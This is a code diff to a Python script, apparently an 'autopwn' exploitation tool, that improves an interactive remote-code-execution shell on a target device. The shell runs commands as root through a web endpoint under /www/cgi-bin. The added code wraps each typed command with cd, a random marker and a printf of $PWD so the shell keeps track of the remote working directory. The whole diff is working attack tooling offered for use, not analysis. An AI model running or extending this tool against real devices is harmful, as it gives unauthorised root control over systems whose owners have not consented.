@@ -7,6 +7,7 @@ import html
 import json
 import os
 import re
+import shlex
 import socket
 try:
     import readline
@@ -261,9 +262,16 @@ def rce_shell(base, host, timeout):
     print("RCE shell：命令以 root 权限执行，输入 exit 退出。")
     if readline:
         readline.set_history_length(1000)
+    cwd = "/www/cgi-bin"
+    status, output = rce_exec(base, "pwd", timeout)
+    if status != "ERR":
+        lines = [line.strip() for line in output.splitlines() if line.strip()]
+        if lines:
+            cwd = lines[-1]
+    marker = "__AUTOPWN_CWD_%s__" % os.urandom(4).hex()
     while True:
         try:
-            line = input("rce@%s:/# " % host)
+            line = input("rce@%s:%s# " % (host, cwd))
         except EOFError:
             print()
             return 0
@@ -278,7 +286,14 @@ def rce_shell(base, host, timeout):
             rce_exec(base, line, min(timeout, 5))
             print("服务器已重启或已关机，脚本已退出，请稍后再重试。")
             return 0
-        status, output = rce_exec(base, line, timeout)
+        wrapped = "cd %s 2>/dev/null; %s; printf '\\n%s%%s\\n' \"$PWD\"" % (shlex.quote(cwd), line, marker)
+        status, output = rce_exec(base, wrapped, timeout)
+        if marker in output:
+            output, new_cwd = output.rsplit(marker, 1)
+            new_cwd = new_cwd.strip().splitlines()
+            if new_cwd:
+                cwd = new_cwd[0]
+            output = output.rstrip()
         if output:
             print(output)
         if status == "ERR":
